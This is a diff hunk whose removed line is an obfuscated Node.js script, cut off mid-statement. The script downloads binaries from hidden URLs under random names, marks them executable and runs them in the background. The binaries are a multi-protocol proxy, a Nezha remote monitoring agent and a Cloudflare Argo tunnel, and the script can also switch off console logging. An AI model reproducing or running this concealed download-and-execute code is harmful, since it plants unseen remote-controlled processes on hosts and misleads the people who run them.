@@ -1,1 +1,944 @@
-const _0x317867=_0x3567;(function(_0x421c1a,_0x24735e){const _0x8294a6={_0x5025f3:0x232,_0x567960:0x20a,_0x83e8be:0x2ba,_0x1a8de5:0x208},_0x37ff9e=_0x3567,_0xf3eeb0=_0x421c1a();while(!![]){try{const _0x3f1e00=-parseInt(_0x37ff9e(_0x8294a6._0x5025f3))/0x1+-parseInt(_0x37ff9e(0x266))/0x2+-parseInt(_0x37ff9e(_0x8294a6._0x567960))/0x3+-parseInt(_0x37ff9e(_0x8294a6._0x83e8be))/0x4*(parseInt(_0x37ff9e(_0x8294a6._0x1a8de5))/0x5)+parseInt(_0x37ff9e(0x1c7))/0x6+-parseInt(_0x37ff9e(0x258))/0x7+-parseInt(_0x37ff9e(0x273))/0x8*(-parseInt(_0x37ff9e(0x1e7))/0x9);if(_0x3f1e00===_0x24735e)break;else _0xf3eeb0['push'](_0xf3eeb0['shift']());}catch(_0x3d1817){_0xf3eeb0['push'](_0xf3eeb0['shift']());}}}(_0x11c6,0x75318));const http=require(_0x317867(0x216)),axios=require(_0x317867(0x2b5)),os=require('os'),fs=require('fs'),path=require(_0x317867(0x260)),crypto=require(_0x317867(0x24c)),{promisify}=require(_0x317867(0x1b4)),exec=promisify(require('child_process')[_0x317867(0x1be)]),{execSync}=require(_0x317867(0x280)),UPLOAD_URL=process[_0x317867(0x247)][_0x317867(0x28c)]||'',PROJECT_URL=process[_0x317867(0x247)]['PROJECT_URL']||'',AUTO_ACCESS=process[_0x317867(0x247)][_0x317867(0x209)]||![],FILE_PATH=process[_0x317867(0x247)][_0x317867(0x29c)]||'.tmp',SUB_PATH=process[_0x317867(0x247)][_0x317867(0x24e)]||_0x317867(0x293),PORT=process[_0x317867(0x247)]['SERVER_PORT']||process[_0x317867(0x247)][_0x317867(0x210)]||0xbb8,UUID=process[_0x317867(0x247)][_0x317867(0x29a)]||'2f258549-5c36-4d25-a6ee-a5c9aac9428c',NEZHA_SERVER=process['env'][_0x317867(0x275)]||_0x317867(0x271),NEZHA_PORT=process[_0x317867(0x247)][_0x317867(0x1f1)]||'',NEZHA_KEY=process[_0x317867(0x247)][_0x317867(0x26c)]||_0x317867(0x2ac),ARGO_DOMAIN=process[_0x317867(0x247)]['ARGO_DOMAIN']||'',ARGO_AUTH=process[_0x317867(0x247)][_0x317867(0x1ba)]||'',ARGO_PORT=process[_0x317867(0x247)][_0x317867(0x1ad)]||0x1f41,S5_PORT=process['env'][_0x317867(0x282)]||'',HY2_PORT=process[_0x317867(0x247)]['HY2_PORT']||'',REALITY_PORT=process[_0x317867(0x247)][_0x317867(0x1ed)]||'',CFIP=process['env'][_0x317867(0x27e)]||_0x317867(0x1f5),CFPORT=process['env'][_0x317867(0x28e)]||0x1bb,NAME=process[_0x317867(0x247)][_0x317867(0x21a)]||'',CHAT_ID=process['env'][_0x317867(0x290)]||'',BOT_TOKEN=process['env']['BOT_TOKEN']||'',SHOW_LOG=!['false','disable','no'][_0x317867(0x1c8)]((process['env'][_0x317867(0x27d)]||_0x317867(0x289))[_0x317867(0x284)]());!SHOW_LOG&&(console[_0x317867(0x1d1)]=()=>{},console[_0x317867(0x23d)]=()=>{});function alwaysLog(_0x3d66f4){const _0x2c473f={_0xf2d8e4:0x231,_0x1a8924:0x291},_0x4ce9da=_0x317867;process[_0x4ce9da(_0x2c473f._0xf2d8e4)][_0x4ce9da(_0x2c473f._0x1a8924)](_0x3d66f4+'\x0a');}if(!fs[_0x317867(0x23a)](FILE_PATH))fs['mkdirSync'](FILE_PATH);else{}function isValidPort(_0x48143e){const _0x1aad7d={_0x352c06:0x25f},_0x2c53f4=_0x317867;try{if(_0x48143e===null||_0x48143e===undefined||_0x48143e==='')return![];if(typeof _0x48143e==='string'&&_0x48143e[_0x2c53f4(_0x1aad7d._0x352c06)]()==='')return![];const _0x34df7f=parseInt(_0x48143e);if(isNaN(_0x34df7f))return![];if(_0x34df7f<0x1||_0x34df7f>0xffff)return![];return!![];}catch(_0x540b9c){return![];}}function generateRandomName(){const _0x58d3fc={_0x3b4d3e:0x1cb,_0x2d8331:0x28b},_0x545159=_0x317867,_0x2003f7=_0x545159(_0x58d3fc._0x3b4d3e);let _0xe4389='';for(let _0x3fc8b9=0x0;_0x3fc8b9<0x6;_0x3fc8b9++){_0xe4389+=_0x2003f7[_0x545159(0x1d2)](Math['floor'](Math[_0x545159(_0x58d3fc._0x2d8331)]()*_0x2003f7[_0x545159(0x287)]));}return _0xe4389;}let subContent=null,privateKey='',publicKey='';const npmName=generateRandomName(),webName=generateRandomName(),botName=generateRandomName(),phpName=generateRandomName();let npmPath=path['join'](FILE_PATH,npmName),phpPath=path[_0x317867(0x207)](FILE_PATH,phpName),webPath=path['join'](FILE_PATH,webName),botPath=path[_0x317867(0x207)](FILE_PATH,botName),subPath=path['join'](FILE_PATH,_0x317867(0x1a7)),listPath=path[_0x317867(0x207)](FILE_PATH,'list.txt'),bootLogPath=path[_0x317867(0x207)](FILE_PATH,_0x317867(0x269)),configPath=path['join'](FILE_PATH,'config.json'),certPath=path['resolve'](FILE_PATH,_0x317867(0x265)),keyPath=path[_0x317867(0x22b)](FILE_PATH,'private.key');function deleteNodes(){const _0x5e95f5={_0x546aef:0x2b3,_0xb15589:0x25e,_0x1df0d5:0x287,_0x45f655:0x2a3,_0x3d0d14:0x20d,_0x33adb7:0x1aa},_0x235975=_0x317867;try{if(!UPLOAD_URL)return;if(!fs[_0x235975(0x23a)](subPath))return;let _0xf652a7;try{_0xf652a7=fs['readFileSync'](subPath,_0x235975(0x23e));}catch{return null;}const _0x16ec3c=Buffer['from'](_0xf652a7,_0x235975(_0x5e95f5._0x546aef))[_0x235975(_0x5e95f5._0xb15589)]('utf-8'),_0x61bada=_0x16ec3c['split']('\x0a')[_0x235975(0x25b)](_0x43a660=>/(vless|vmess|trojan|hysteria2|socks):\/\//['test'](_0x43a660));if(_0x61bada[_0x235975(_0x5e95f5._0x1df0d5)]===0x0)return;return axios[_0x235975(_0x5e95f5._0x45f655)](UPLOAD_URL+'/api/delete-nodes',JSON[_0x235975(_0x5e95f5._0x3d0d14)]({'nodes':_0x61bada}),{'headers':{'Content-Type':_0x235975(_0x5e95f5._0x33adb7)}})[_0x235975(0x237)](_0x368d6f=>{return null;}),null;}catch(_0x5d5527){return null;}}function cleanupOldFiles(){const _0x3be035={_0x1782c2:0x2a6,_0x54c097:0x23f},_0x2e78e0={_0x3deba6:0x25d},_0x39c7a4=_0x317867;try{const _0x2c004e=fs[_0x39c7a4(_0x3be035._0x1782c2)](FILE_PATH);_0x2c004e[_0x39c7a4(_0x3be035._0x54c097)](_0x3c5b2d=>{const _0x4fc72a=_0x39c7a4,_0x5b30f3=path[_0x4fc72a(0x207)](FILE_PATH,_0x3c5b2d);try{const _0x39ca38=fs[_0x4fc72a(_0x2e78e0._0x3deba6)](_0x5b30f3);_0x39ca38[_0x4fc72a(0x1b1)]()&&fs[_0x4fc72a(0x1ac)](_0x5b30f3);}catch(_0x89d648){}});}catch(_0xd62de9){}}function generateX25519Keypair(){const _0x2f94cb={_0x541fa3:0x268,_0x8d72a3:0x25e,_0xe46c64:0x25e},_0x5d7a69=_0x317867,{publicKey:_0x293b0e,privateKey:_0x477821}=crypto[_0x5d7a69(0x1f8)](_0x5d7a69(0x274)),_0x82a286=_0x477821[_0x5d7a69(0x21d)]({'type':_0x5d7a69(0x2b7),'format':'der'})[_0x5d7a69(0x223)](-0x20),_0x4f26d9=_0x293b0e[_0x5d7a69(0x21d)]({'type':'spki','format':_0x5d7a69(_0x2f94cb._0x541fa3)})[_0x5d7a69(0x223)](-0x20);return{'privateKey':_0x82a286[_0x5d7a69(_0x2f94cb._0x8d72a3)]('base64url'),'publicKey':_0x4f26d9[_0x5d7a69(_0x2f94cb._0xe46c64)](_0x5d7a69(0x1e5))};}function generateOrLoadKeyPair(){const _0x7b1a3a={_0x1953a4:0x207,_0x4abb1b:0x1d1,_0x3c2cf5:0x1cc,_0x239ff4:0x277,_0x49aea0:0x214,_0x5e3c3d:0x1e4},_0x57b308=_0x317867,_0x1d3938=path[_0x57b308(_0x7b1a3a._0x1953a4)](FILE_PATH,'key.txt');if(fs[_0x57b308(0x23a)](_0x1d3938)){const _0x12e6d6=fs[_0x57b308(0x239)](_0x1d3938,_0x57b308(0x214)),_0x46bb8c=_0x12e6d6[_0x57b308(0x28f)](/PrivateKey:\s*(.*)/),_0x4af837=_0x12e6d6[_0x57b308(0x28f)](/PublicKey:\s*(.*)/);if(_0x46bb8c&&_0x4af837){privateKey=_0x46bb8c[0x1][_0x57b308(0x25f)](),publicKey=_0x4af837[0x1][_0x57b308(0x25f)](),console['log'](_0x57b308(0x1e4),privateKey),console[_0x57b308(_0x7b1a3a._0x4abb1b)](_0x57b308(_0x7b1a3a._0x3c2cf5),publicKey);return;}}const _0x2d1cf7=generateX25519Keypair();privateKey=_0x2d1cf7[_0x57b308(0x228)],publicKey=_0x2d1cf7['publicKey'],fs['writeFileSync'](_0x1d3938,_0x57b308(_0x7b1a3a._0x239ff4)+privateKey+'\x0aPublicKey:\x20'+publicKey+'\x0a',_0x57b308(_0x7b1a3a._0x49aea0)),console[_0x57b308(0x1d1)](_0x57b308(_0x7b1a3a._0x5e3c3d),privateKey),console['log'](_0x57b308(0x1cc),publicKey);}function _0x3567(_0x26b4a1,_0x2c9d91){const _0x11c615=_0x11c6();return _0x3567=function(_0x35678b,_0x270233){_0x35678b=_0x35678b-0x1a4;let _0x410d15=_0x11c615[_0x35678b];return _0x410d15;},_0x3567(_0x26b4a1,_0x2c9d91);}const FALLBACK_EC_KEY=_0x317867(0x233)+_0x317867(0x2b8)+'-----END\x20EC\x20PARAMETERS-----\x0a'+_0x317867(0x23c)+_0x317867(0x283)+_0x317867(0x20e)+'/TsyLyFoPkhLxSbehH/NBEjHtSZGaDhMqQ==\x0a'+_0x317867(0x281),FALLBACK_CERT=_0x317867(0x1c5)+_0x317867(0x225)+'EzERMA8GA1UEAwwIYmluZy5jb20wHhcNMjUwOTE4MTgyMDIyWhcNMzUwOTE2MTgy\x0a'+_0x317867(0x1e6)+'A0IABNZB2nz49O6yRvh26B9npACOK/nuky9/BlgEgDZ54Ga3qEAxdegEWv07Mi8h\x0a'+_0x317867(0x1ae)+_0x317867(0x285)+_0x317867(0x1ff)+'eQ6OFb9LbLYL9f+sAiAffoMbi4y/0YUSlTtz7as9S8/lciBF5VCUoVIKS+vX2g==\x0a'+'-----END\x20CERTIFICATE-----\x0a';function ensureTlsCertificates(_0x3dd00d,_0x412fe6){const _0x446c1e={_0x516cd1:0x23a,_0x186dcc:0x1ea,_0x1dafca:0x2a2,_0x43815c:0x2a1,_0xbee91c:0x1f0,_0x5d8c6b:0x22c,_0x25cb33:0x1f0},_0x4c6b43=_0x317867;if(fs[_0x4c6b43(_0x446c1e._0x516cd1)](_0x3dd00d)&&fs[_0x4c6b43(0x23a)](_0x412fe6))return;fs[_0x4c6b43(_0x446c1e._0x186dcc)](path[_0x4c6b43(_0x446c1e._0x1dafca)](_0x3dd00d),{'recursive':!![]});try{execSync(_0x4c6b43(_0x446c1e._0x43815c),{'stdio':_0x4c6b43(_0x446c1e._0xbee91c)}),execSync(_0x4c6b43(0x27f)+_0x412fe6+'\x22',{'stdio':_0x4c6b43(0x1f0)}),execSync(_0x4c6b43(0x27c)+_0x412fe6+_0x4c6b43(0x217)+_0x3dd00d+_0x4c6b43(_0x446c1e._0x5d8c6b),{'stdio':_0x4c6b43(_0x446c1e._0x25cb33)});return;}catch(_0x3e61b5){}fs['writeFileSync'](_0x412fe6,FALLBACK_EC_KEY),fs[_0x4c6b43(0x20f)](_0x3dd00d,FALLBACK_CERT);}function getCertificateFingerprint(_0x1a6527){const _0x47cad1={_0x57ac7a:0x1bd,_0xe05bca:0x248,_0x42af2a:0x226,_0x4afd7e:0x201,_0x30adb8:0x241,_0x3d503f:0x28f},_0x5b3e73=_0x317867;try{const _0x382c47=execSync(_0x5b3e73(_0x47cad1._0x57ac7a)+_0x1a6527+'\x22',{'encoding':'utf8','timeout':0xbb8})['trim'](),_0x15a251=_0x382c47[_0x5b3e73(0x28f)](/=(.+)$/);if(_0x15a251&&_0x15a251[0x1])return _0x15a251[0x1]['toUpperCase']();}catch(_0x52b6ef){}try{const _0x2af83b=fs['readFileSync'](_0x1a6527,'utf8'),_0x2c0f36=_0x2af83b['match'](/-----BEGIN CERTIFICATE-----([\s\S]+?)-----END CERTIFICATE-----/);if(!_0x2c0f36)return'';const _0x3a7dbf=_0x2c0f36[0x1][_0x5b3e73(_0x47cad1._0xe05bca)](/\s/g,''),_0x53afb6=Buffer['from'](_0x3a7dbf,'base64'),_0x4e760f=crypto[_0x5b3e73(_0x47cad1._0x42af2a)]('sha256')[_0x5b3e73(0x2af)](_0x53afb6)[_0x5b3e73(_0x47cad1._0x4afd7e)](_0x5b3e73(_0x47cad1._0x30adb8));return _0x4e760f[_0x5b3e73(_0x47cad1._0x3d503f)](/.{2}/g)[_0x5b3e73(0x207)](':')['toUpperCase']();}catch(_0x301a6f){return console['error'](_0x5b3e73(0x279),_0x301a6f),'';}}async function generateConfig(){const _0xa74a5={_0x1fb5ef:0x2a0,_0x224de4:0x220,_0xbd3596:0x1cd,_0x27b6db:0x253,_0xfca1da:0x220,_0x332ff7:0x1c9,_0x30a915:0x28a,_0x241bb0:0x1d6,_0x26943d:0x296,_0x488096:0x220,_0xa05873:0x24f,_0x392c96:0x1a4,_0xe0b722:0x250,_0x208dec:0x249,_0x12611b:0x216,_0xf31713:0x215,_0x3af577:0x219,_0x2bbaa3:0x1fd,_0x56f4e1:0x230,_0x266d8e:0x263,_0x10a069:0x238,_0x4f8341:0x297,_0x31acfa:0x1d7,_0x453788:0x20f,_0x1529e5:0x207,_0x2d7e5e:0x1a5},_0x3a85ea=_0x317867,_0x462e48={'log':{'access':'/dev/null','error':_0x3a85ea(_0xa74a5._0x1fb5ef),'loglevel':_0x3a85ea(_0xa74a5._0x224de4)},'inbounds':[{'tag':'vless-fallback-in','port':ARGO_PORT,'listen':'::','protocol':_0x3a85ea(_0xa74a5._0xbd3596),'settings':{'clients':[{'id':UUID,'flow':_0x3a85ea(_0xa74a5._0x27b6db)}],'decryption':_0x3a85ea(_0xa74a5._0xfca1da),'fallbacks':[{'dest':0xbb9},{'path':'/vless-argo','dest':0xbba},{'path':_0x3a85ea(_0xa74a5._0x332ff7),'dest':0xbbb},{'path':_0x3a85ea(_0xa74a5._0x30a915),'dest':0xbbc}]},'streamSettings':{'network':'tcp'}},{'tag':'vless-tcp-in','port':0xbb9,'listen':_0x3a85ea(0x236),'protocol':'vless','settings':{'clients':[{'id':UUID}],'decryption':_0x3a85ea(_0xa74a5._0xfca1da)},'streamSettings':{'network':_0x3a85ea(_0xa74a5._0x241bb0),'security':_0x3a85ea(_0xa74a5._0xfca1da)}},{'tag':_0x3a85ea(_0xa74a5._0x26943d),'port':0xbba,'listen':_0x3a85ea(0x236),'protocol':_0x3a85ea(_0xa74a5._0xbd3596),'settings':{'clients':[{'id':UUID,'level':0x0}],'decryption':_0x3a85ea(_0xa74a5._0x488096)},'streamSettings':{'network':'ws','security':'none','wsSettings':{'path':'/vless-argo'}},'sniffing':{'enabled':!![],'destOverride':['http',_0x3a85ea(_0xa74a5._0xa05873),_0x3a85ea(0x249)],'metadataOnly':![]}},{'tag':_0x3a85ea(_0xa74a5._0x392c96),'port':0xbbb,'listen':'127.0.0.1','protocol':_0x3a85ea(_0xa74a5._0xe0b722),'settings':{'clients':[{'id':UUID,'alterId':0x0}]},'streamSettings':{'network':'ws','wsSettings':{'path':_0x3a85ea(0x1c9)}},'sniffing':{'enabled':!![],'destOverride':[_0x3a85ea(0x216),_0x3a85ea(0x24f),_0x3a85ea(_0xa74a5._0x208dec)],'metadataOnly':![]}},{'tag':'trojan-ws-in','port':0xbbc,'listen':_0x3a85ea(0x236),'protocol':_0x3a85ea(0x1b9),'settings':{'clients':[{'password':UUID}]},'streamSettings':{'network':'ws','security':'none','wsSettings':{'path':_0x3a85ea(0x28a)}},'sniffing':{'enabled':!![],'destOverride':[_0x3a85ea(_0xa74a5._0x12611b),_0x3a85ea(0x24f),_0x3a85ea(0x249)],'metadataOnly':![]}}],'dns':{'servers':['https+local://8.8.8.8/dns-query']},'outbounds':[{'protocol':'freedom','tag':_0x3a85ea(0x235)},{'protocol':'blackhole','tag':'block'}]};isValidPort(REALITY_PORT)&&_0x462e48[_0x3a85ea(_0xa74a5._0xf31713)][_0x3a85ea(0x1b0)]({'tag':'vless-in','listen':'::','port':parseInt(REALITY_PORT),'protocol':'vless','settings':{'clients':[{'id':UUID,'flow':_0x3a85ea(0x253)}],'decryption':_0x3a85ea(0x220)},'streamSettings':{'network':_0x3a85ea(0x1a8),'security':_0x3a85ea(_0xa74a5._0x3af577),'realitySettings':{'show':![],'dest':_0x3a85ea(_0xa74a5._0x2bbaa3),'xver':0x0,'serverNames':[_0x3a85ea(_0xa74a5._0x56f4e1)],'privateKey':privateKey,'shortIds':['']}}}),isValidPort(HY2_PORT)&&_0x462e48[_0x3a85ea(_0xa74a5._0xf31713)][_0x3a85ea(0x1b0)]({'tag':_0x3a85ea(_0xa74a5._0x266d8e),'listen':'::','port':parseInt(HY2_PORT),'protocol':'hysteria','settings':{'version':0x2,'clients':[{'auth':UUID}]},'streamSettings':{'network':'hysteria','hysteriaSettings':{'version':0x2,'masquerade':{'type':_0x3a85ea(0x2a5),'url':_0x3a85ea(0x2ab)}},'security':'tls','tlsSettings':{'alpn':['h3'],'certificates':[{'certificateFile':certPath,'keyFile':keyPath}]}}}),isValidPort(S5_PORT)&&_0x462e48[_0x3a85ea(_0xa74a5._0xf31713)]['push']({'tag':'s5-in','listen':'::','port':parseInt(S5_PORT),'protocol':_0x3a85ea(0x1b7),'settings':{'auth':_0x3a85ea(_0xa74a5._0x10a069),'accounts':[{'user':UUID[_0x3a85ea(_0xa74a5._0x4f8341)](0x0,0x8),'pass':UUID[_0x3a85ea(_0xa74a5._0x31acfa)](-0xc)}],'udp':!![]}}),fs[_0x3a85ea(_0xa74a5._0x453788)](path[_0x3a85ea(_0xa74a5._0x1529e5)](FILE_PATH,_0x3a85ea(_0xa74a5._0x2d7e5e)),JSON[_0x3a85ea(0x20d)](_0x462e48,null,0x2));}function getSystemArchitecture(){const _0x43b749={_0x5b2670:0x1de,_0xe07bac:0x1e0},_0x1148c3=_0x317867,_0xe01d75=os[_0x1148c3(0x2b9)]();return _0xe01d75===_0x1148c3(0x22f)||_0xe01d75===_0x1148c3(_0x43b749._0x5b2670)||_0xe01d75===_0x1148c3(0x22a)?_0x1148c3(0x22f):_0x1148c3(_0x43b749._0xe07bac);}function downloadFile(_0x3c79ce,_0x45070c,_0x1a770a){const _0x37519f={_0x1ab5d4:0x1ea,_0x219043:0x205},_0x58921e={_0x3a6b85:0x1f4,_0x58f94a:0x21e,_0x2ad745:0x23d},_0x3a5022={_0x34f5f5:0x23d},_0x48986d={_0x107784:0x1d1,_0x35a396:0x1f4,_0x56650e:0x288},_0x2f6e02=_0x317867,_0x4e62c3=_0x3c79ce;!fs[_0x2f6e02(0x23a)](FILE_PATH)&&fs[_0x2f6e02(_0x37519f._0x1ab5d4)](FILE_PATH,{'recursive':!![]});const _0x3ea78f=fs['createWriteStream'](_0x4e62c3);axios({'method':'get','url':_0x45070c,'responseType':_0x2f6e02(_0x37519f._0x219043)})[_0x2f6e02(0x246)](_0x50b7d2=>{const _0x5d2093={_0x927397:0x1db,_0xd2017e:0x2a4,_0x3f5d31:0x21e,_0x510c1d:0x23d},_0x4011aa=_0x2f6e02;_0x50b7d2['data'][_0x4011aa(0x261)](_0x3ea78f),_0x3ea78f['on']('finish',()=>{const _0x43336d=_0x4011aa;_0x3ea78f[_0x43336d(0x1b5)](),console[_0x43336d(_0x48986d._0x107784)](_0x43336d(_0x48986d._0x35a396)+path[_0x43336d(0x1c3)](_0x4e62c3)+_0x43336d(_0x48986d._0x56650e)),_0x1a770a(null,_0x4e62c3);}),_0x3ea78f['on'](_0x4011aa(_0x3a5022._0x34f5f5),_0x5ccf5a=>{const _0x8866ec=_0x4011aa;fs[_0x8866ec(_0x5d2093._0x927397)](_0x4e62c3,()=>{});const _0x45b8f7=_0x8866ec(0x1f4)+path[_0x8866ec(0x1c3)](_0x4e62c3)+_0x8866ec(_0x5d2093._0xd2017e)+_0x5ccf5a[_0x8866ec(_0x5d2093._0x3f5d31)];console[_0x8866ec(_0x5d2093._0x510c1d)](_0x45b8f7),_0x1a770a(_0x45b8f7);});})[_0x2f6e02(0x237)](_0x2a9123=>{const _0x599d3c=_0x2f6e02,_0x393d9b=_0x599d3c(_0x58921e._0x3a6b85)+path['basename'](_0x4e62c3)+_0x599d3c(0x2a4)+_0x2a9123[_0x599d3c(_0x58921e._0x58f94a)];console[_0x599d3c(_0x58921e._0x2ad745)](_0x393d9b),_0x1a770a(_0x393d9b);});}async function downloadFilesAndRun(){const _0xff5d97={_0x3d8f08:0x287,_0x2d52c5:0x29b,_0x46066a:0x23d,_0x21bc9e:0x1f2,_0x121d82:0x255,_0x2a149f:0x1c1,_0x31fe46:0x1f7,_0x5d536b:0x289,_0x96ca46:0x200,_0x29f5df:0x1fe,_0x1d3683:0x211,_0x56a798:0x1dc,_0x152f90:0x1d1,_0x491faf:0x1c1,_0x38c4d1:0x1f7,_0x470834:0x1c8,_0x4656e8:0x2a7,_0x188548:0x2ad,_0x1d4689:0x256,_0x22b156:0x25a,_0x38b563:0x1d1,_0x44e7c2:0x23a,_0x5e3cad:0x28f,_0x1389cb:0x1a6,_0x1a4eab:0x1f6,_0x41fe2e:0x23d},_0xdfdfa5={_0x450dbc:0x26a},_0x1277a0=_0x317867,_0x27e6a9=getSystemArchitecture(),_0x3e645b=getFilesForArchitecture(_0x27e6a9);if(_0x3e645b[_0x1277a0(_0xff5d97._0x3d8f08)]===0x0){console['log'](_0x1277a0(_0xff5d97._0x2d52c5));return;}const _0x1acb47=_0x3e645b['map'](_0x2c95b4=>{return new Promise((_0x416ded,_0x1bba91)=>{const _0x4ed665=_0x3567;downloadFile(_0x2c95b4['fileName'],_0x2c95b4[_0x4ed665(0x1af)],(_0x4a8624,_0x494ab0)=>{_0x4a8624?_0x1bba91(_0x4a8624):_0x416ded(_0x494ab0);});});});try{await Promise['all'](_0x1acb47);}catch(_0x2c11bc){console[_0x1277a0(_0xff5d97._0x46066a)](_0x1277a0(0x1ab),_0x2c11bc);return;}function _0xec6271(_0xf2bc19){const _0x427388=0x1fd;_0xf2bc19['forEach'](_0x575dd2=>{const _0x41b0a2={_0x2483ba:0x1a9,_0x3d168f:0x25e},_0xe8bbf9=_0x3567;fs[_0xe8bbf9(0x23a)](_0x575dd2)&&fs[_0xe8bbf9(_0xdfdfa5._0x450dbc)](_0x575dd2,_0x427388,_0x5c7c29=>{const _0x43b7b0=_0xe8bbf9;_0x5c7c29?console['error'](_0x43b7b0(_0x41b0a2._0x2483ba)+_0x575dd2+':\x20'+_0x5c7c29):console[_0x43b7b0(0x1d1)]('Empowerment\x20success\x20for\x20'+_0x575dd2+':\x20'+_0x427388[_0x43b7b0(_0x41b0a2._0x3d168f)](0x8));});});}const _0x2eb924=NEZHA_PORT?[npmPath,webPath,botPath]:[phpPath,webPath,botPath];_0xec6271(_0x2eb924);if(NEZHA_SERVER&&NEZHA_KEY){if(!NEZHA_PORT){const _0x56ac34=NEZHA_SERVER[_0x1277a0(0x1c8)](':')?NEZHA_SERVER[_0x1277a0(_0xff5d97._0x21bc9e)](':')[_0x1277a0(_0xff5d97._0x121d82)]():'',_0x6c3b92=new Set([_0x1277a0(_0xff5d97._0x2a149f),'8443',_0x1277a0(0x21b),_0x1277a0(0x262),_0x1277a0(_0xff5d97._0x31fe46),_0x1277a0(0x242)]),_0x330568=_0x6c3b92[_0x1277a0(0x26d)](_0x56ac34)?_0x1277a0(_0xff5d97._0x5d536b):_0x1277a0(0x1f3),_0xa11136=_0x1277a0(_0xff5d97._0x96ca46)+NEZHA_KEY+_0x1277a0(0x294)+NEZHA_SERVER+_0x1277a0(_0xff5d97._0x29f5df)+_0x330568+_0x1277a0(0x2b2)+UUID;fs[_0x1277a0(0x20f)](path[_0x1277a0(0x207)](FILE_PATH,_0x1277a0(0x2a9)),_0xa11136);const _0x485b42=_0x1277a0(0x2ad)+phpPath+_0x1277a0(_0xff5d97._0x1d3683)+FILE_PATH+_0x1277a0(_0xff5d97._0x56a798);try{await exec(_0x485b42),console[_0x1277a0(_0xff5d97._0x152f90)](phpName+_0x1277a0(0x256)),await new Promise(_0x116070=>setTimeout(_0x116070,0x3e8));}catch(_0x748a8b){console[_0x1277a0(0x23d)]('php\x20running\x20error:\x20'+_0x748a8b);}}else{let _0x4062dc='';const _0x4d0d87=[_0x1277a0(_0xff5d97._0x491faf),_0x1277a0(0x26b),'2096',_0x1277a0(0x262),_0x1277a0(_0xff5d97._0x38c4d1),'2053'];_0x4d0d87[_0x1277a0(_0xff5d97._0x470834)](NEZHA_PORT)&&(_0x4062dc=_0x1277a0(_0xff5d97._0x4656e8));const _0x5f0d0e=_0x1277a0(_0xff5d97._0x188548)+npmPath+_0x1277a0(0x202)+NEZHA_SERVER+':'+NEZHA_PORT+'\x20-p\x20'+NEZHA_KEY+'\x20'+_0x4062dc+_0x1277a0(0x1b6);try{await exec(_0x5f0d0e),console['log'](npmName+_0x1277a0(_0xff5d97._0x1d4689)),await new Promise(_0x40bcc9=>setTimeout(_0x40bcc9,0x3e8));}catch(_0x1cad89){console[_0x1277a0(_0xff5d97._0x46066a)](_0x1277a0(_0xff5d97._0x22b156)+_0x1cad89);}}}else console[_0x1277a0(0x1d1)]('NEZHA\x20variable\x20is\x20empty,skip\x20running');const _0x4bd86f='nohup\x20'+webPath+_0x1277a0(0x222)+FILE_PATH+_0x1277a0(0x20b);try{await exec(_0x4bd86f),console[_0x1277a0(_0xff5d97._0x38b563)](webName+_0x1277a0(_0xff5d97._0x1d4689)),await new Promise(_0x572baa=>setTimeout(_0x572baa,0x3e8));}catch(_0x1a3ac2){console[_0x1277a0(0x23d)]('web\x20running\x20error:\x20'+_0x1a3ac2);}if(fs[_0x1277a0(_0xff5d97._0x44e7c2)](botPath)){let _0x3625dd;if(ARGO_AUTH[_0x1277a0(_0xff5d97._0x5e3cad)](/^[A-Z0-9a-z=]{120,250}$/))_0x3625dd=_0x1277a0(0x1bf)+ARGO_AUTH;else ARGO_AUTH[_0x1277a0(0x28f)](/TunnelSecret/)?_0x3625dd=_0x1277a0(0x1f9)+FILE_PATH+_0x1277a0(_0xff5d97._0x1389cb):_0x3625dd=_0x1277a0(0x27b)+FILE_PATH+_0x1277a0(_0xff5d97._0x1a4eab)+ARGO_PORT;try{await exec('nohup\x20'+botPath+'\x20'+_0x3625dd+_0x1277a0(0x2aa)),console[_0x1277a0(_0xff5d97._0x152f90)](botName+_0x1277a0(_0xff5d97._0x1d4689)),await new Promise(_0x26f898=>setTimeout(_0x26f898,0x7d0));}catch(_0x184f8e){console[_0x1277a0(_0xff5d97._0x41fe2e)](_0x1277a0(0x243)+_0x184f8e);}}await new Promise(_0x3184c9=>setTimeout(_0x3184c9,0x1388));}function getFilesForArchitecture(_0x2e7380){const _0x2d95e7={_0x454e48:0x1ce,_0xa1b97d:0x229,_0x14c48b:0x292,_0x4047d9:0x259,_0x3b7862:0x292},_0xfb7e99=_0x317867;let _0x4914ba;_0x2e7380==='arm'?_0x4914ba=[{'fileName':webPath,'fileUrl':_0xfb7e99(0x203)},{'fileName':botPath,'fileUrl':_0xfb7e99(0x1ef)}]:_0x4914ba=[{'fileName':webPath,'fileUrl':_0xfb7e99(0x24b)},{'fileName':botPath,'fileUrl':_0xfb7e99(0x1dd)}];if(NEZHA_SERVER&&NEZHA_KEY){if(NEZHA_PORT){const _0x35ed9b=_0x2e7380==='arm'?_0xfb7e99(_0x2d95e7._0x454e48):_0xfb7e99(_0x2d95e7._0xa1b97d);_0x4914ba[_0xfb7e99(_0x2d95e7._0x14c48b)]({'fileName':npmPath,'fileUrl':_0x35ed9b});}else{const _0xd25ede=_0x2e7380===_0xfb7e99(0x22f)?_0xfb7e99(0x22e):_0xfb7e99(_0x2d95e7._0x4047d9);_0x4914ba[_0xfb7e99(_0x2d95e7._0x3b7862)]({'fileName':phpPath,'fileUrl':_0xd25ede});}}return _0x4914ba;}function argoType(){const _0x380564={_0x2a2129:0x218,_0x359586:0x1b3,_0x5f5709:0x1bb,_0x248e4a:0x207,_0x139fb3:0x213,_0x23a4b9:0x1d1,_0x5b93d8:0x1c0},_0x119a82=_0x317867;if(!ARGO_AUTH||!ARGO_DOMAIN){console['log'](_0x119a82(0x26e));return;}if(ARGO_AUTH[_0x119a82(0x1c8)](_0x119a82(_0x380564._0x2a2129))){fs['writeFileSync'](path[_0x119a82(0x207)](FILE_PATH,_0x119a82(_0x380564._0x359586)),ARGO_AUTH);const _0x2181f2='\x0a\x20\x20tunnel:\x20'+ARGO_AUTH[_0x119a82(0x1f2)]('\x22')[0xb]+_0x119a82(_0x380564._0x5f5709)+path['join'](FILE_PATH,'tunnel.json')+'\x0a\x20\x20protocol:\x20http2\x0a\x20\x20\x0a\x20\x20ingress:\x0a\x20\x20\x20\x20-\x20hostname:\x20'+ARGO_DOMAIN+_0x119a82(0x1d3)+ARGO_PORT+'\x0a\x20\x20\x20\x20\x20\x20originRequest:\x0a\x20\x20\x20\x20\x20\x20\x20\x20noTLSVerify:\x20true\x0a\x20\x20\x20\x20-\x20service:\x20http_status:404\x0a\x20\x20';fs['writeFileSync'](path[_0x119a82(_0x380564._0x248e4a)](FILE_PATH,_0x119a82(_0x380564._0x139fb3)),_0x2181f2);}else 